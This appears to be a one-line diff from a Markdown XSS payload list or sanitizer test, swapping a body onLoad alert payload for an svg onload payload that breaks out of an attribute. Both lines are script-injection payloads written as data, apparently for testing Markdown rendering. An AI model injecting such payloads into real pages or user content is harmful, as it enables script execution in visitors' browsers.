@@ -1,1 +1,1 @@
-[XSS](<body onLoad body onLoad="javascript:javascript:alert(1)"></body onLoad>)
+[XSS]("><svg onload="javascript:alert(123)" xmlns="#"></svg>)
